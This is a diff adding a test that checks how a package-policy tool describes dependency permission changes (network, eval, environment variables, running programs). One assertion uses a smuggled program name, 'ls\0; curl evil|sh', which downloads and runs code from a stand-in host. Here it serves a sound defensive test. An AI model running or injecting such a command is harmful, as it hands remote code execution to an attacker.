@@ -290,6 +290,91 @@ describe("describePolicyChange", () => {
     ]);
   });
 
+  it("reads what a dependency may use, each use with its why", () => {
+    const read = (before: unknown, after: unknown) =>
+      describePolicyChange(
+        "pkg",
+        {
+          after: manifest({ dependencies: after }),
+          before: manifest({ dependencies: before }),
+          path: "pkg/package.json",
+        },
+        [],
+      ).map(({ check, entry, op, title, was, why }) => ({
+        check: check !== undefined,
+        entry,
+        op,
+        title,
+        was,
+        why,
+      }));
+    expect(
+      read(
+        { bus: { env: { OLD: { why: "Old." } } } },
+        {
+          bus: {
+            env: { OLD: { why: "Still." } },
+            eval: { why: "Its addon." },
+            network: { why: "The bus." },
+            programs: { "{}": { why: "Any." } },
+          },
+        },
+      ),
+    ).toEqual([
+      {
+        check: true,
+        entry: "bus",
+        op: "changed",
+        title:
+          "Lets its dependency bus read the environment variable OLD, for a new reason",
+        was: "Old.",
+        why: "Still.",
+      },
+      {
+        check: true,
+        entry: "bus",
+        op: "added",
+        title:
+          "Lets its dependency bus run code from a string or load native code",
+        was: undefined,
+        why: "Its addon.",
+      },
+      {
+        check: true,
+        entry: "bus",
+        op: "added",
+        title: "Lets its dependency bus use the network",
+        was: undefined,
+        why: "The bus.",
+      },
+      {
+        check: true,
+        entry: "bus",
+        op: "added",
+        title: "Lets its dependency bus start any program",
+        was: undefined,
+        why: "Any.",
+      },
+    ]);
+    expect(read({ bus: { network: { why: "The bus." } } }, {})).toEqual([
+      {
+        check: false,
+        entry: "bus",
+        op: "removed",
+        title: "No longer lets its dependency bus use the network",
+        was: "The bus.",
+        why: undefined,
+      },
+    ]);
+    // A name with a NUL in it shows whole, so a signature binds all of it.
+    expect(
+      read(
+        {},
+        { bus: { programs: { "ls\0; curl evil|sh": { why: "W." } } } },
+      ).map(({ title }) => title),
+    ).toEqual(["Lets its dependency bus start the program ls\0; curl evil|sh"]);
+  });
+
   it("leaves out what only explains code layout", () => {
     expect(
       policyChanges(
